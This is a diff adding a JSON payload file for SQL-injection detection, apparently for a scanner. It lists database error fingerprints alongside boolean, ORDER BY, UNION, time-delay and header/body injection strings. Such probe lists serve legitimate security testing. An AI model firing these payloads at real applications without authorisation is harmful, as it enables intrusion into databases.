@@ -1,0 +1,8 @@
+{
+  "fingerprints": ["SQL syntax", "mysql", "postgres", "syntax error", "ODBC", "SQLite", "unterminated quoted string"],
+  "boolean_based": ["'", "' OR '1'='1'--", "1 AND 1=1", "1 AND 1=2"],
+  "order_by": ["1 ORDER BY 1", "1 ORDER BY 5", "1 ORDER BY 20"],
+  "union_based": ["' UNION SELECT NULL--", "' UNION SELECT NULL,NULL--", "') UNION SELECT NULL,NULL,NULL--"],
+  "time_based": ["1 AND SLEEP(5)", "1'; WAITFOR DELAY '0:0:5'--", "1 AND pg_sleep(5)"],
+  "body_and_header_inputs": ["{\"id\":\"1'\"}", "X-Forwarded-For: 127.0.0.1'"]
+}
